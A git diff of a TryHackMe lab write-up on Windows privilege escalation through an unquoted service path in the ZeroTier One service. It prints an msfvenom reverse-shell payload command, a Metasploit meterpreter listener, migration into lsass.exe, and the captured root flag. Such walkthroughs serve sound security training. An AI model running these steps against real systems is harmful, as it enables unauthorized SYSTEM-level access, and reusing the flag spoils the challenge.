@@ -299,32 +299,58 @@ Start-Service -name zerotieroneservice
 
 ---
 
-### 3.2 Exploiting Unquoted Service Path
-The enumeration revealed an **Unquoted Service Path** vulnerability in the **ZeroTier One** service, which runs with `LocalSystem` privileges and features write permissions along an intermediate directory in its path.
 
-A malicious executable was generated on the attacker machine using `msfvenom`:
+
+## 🚀 Exploitation & Post-Exploitation Steps
+
+### 1. Setting Up the Metasploit Listener
+First, launch `msfconsole` and configure `multi/handler` with the `windows/meterpreter/reverse_tcp` payload to catch the incoming reverse shell:
 
 ```bash
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 -f exe -o ZeroTier.exe
+msfconsole -q
+use multi/handler
+set lhost 192.168.132.225
+set payload windows/meterpreter/reverse_tcp
+run
 ```
 
-After placing `ZeroTier.exe` in the writable directory and starting a Netcat listener (`nc -lvnp 4444`) on the attacker machine, the service was restarted:
+### 2. Receiving the Session & Checking Privileges
+A reverse Meterpreter session was received from the target machine (`10.48.167.61`). Although the initial session died unexpectedly, restarting the handler established a new session (`session 2`) with `NT AUTHORITY\SYSTEM` privileges:
 
-```powershell
-sc stop "ZeroTierOneService"
-sc start "ZeroTierOneService"
+```text
+meterpreter > getuid
+Server username: NT AUTHORITY\SYSTEM
 ```
 
-Upon restarting, a reverse shell was caught as `NT AUTHORITY\SYSTEM`, allowing retrieval of the root flag from `C:\Users\Administrator\Desktop\root.txt`.
+### 3. Process Migration
+To prevent the session from dying again and ensure stability, the Meterpreter process was migrated into a stable system process (`lsass.exe` - PID 640):
 
-#### Proof of Concept — Payload Execution & Root Flag
-![Figure 8: Payload Generation and Transfer](./PoC/08_payload_placement.png)
-*Figure 8: Generating `ZeroTier.exe` with `msfvenom` and placing it in the hijackable service path directory.*
+```text
+meterpreter > migrate -N lsass.exe
+[*] Migrating from 5692 to 640 ...
+[*] Migration completed successfully.
+```
 
-![Figure 9: SYSTEM Reverse Shell and Root Flag](./PoC/09_root_flag.png)
-*Figure 9: Catching the `NT AUTHORITY\SYSTEM` reverse shell upon service restart and reading `root.txt`.*
+### 4. Capturing the Root Flag
+Finally, read the `root.txt` file from the Administrator's Desktop directory to retrieve the final flag:
+
+```text
+meterpreter > cat C:\\Users\\Administrator\\Desktop\\root.txt
+THM{1a1fa94875421296331f145971ca4881}
+```
 
 ---
+
+#### 📸 Proof of Concept (PoC):
+
+> **Note:** Upload your screenshots to a `PoC` folder in your repository and update the image filenames below accordingly.
+
+* **Listener Setup & Initial Session:**
+  ![Listener Setup](./PoC/Screenshot_29.png)
+
+* **Process Migration & Root Flag:**
+  ![Root Flag](./PoC/Screenshot_28.png)
+
 
 ## 🛡️ 4. Remediation & Mitigation
 
@@ -334,15 +360,6 @@ Upon restarting, a reverse shell was caught as `NT AUTHORITY\SYSTEM`, allowing r
 
 ---
 
-## 📂 Repository Screenshot Structure (`PoC/`)
-Ensure your screenshots match the filenames below inside your `PoC/` folder:
-* `01_nmap_scan.png`
-* `02_smb_enum.png`
-* `03_github_commit.png`
-* `04_kerberoasting.png`
-* `05_hashcat_crack.png`
-* `06_user_flag.png`
-* `07_powerup_enum.png`
-* `08_payload_placement.png`
-* `09_root_flag.png`
+## ⚠️ Disclaimer
+> This write-up is documented strictly for educational purposes and authorized security research within the TryHackMe lab environment.
 
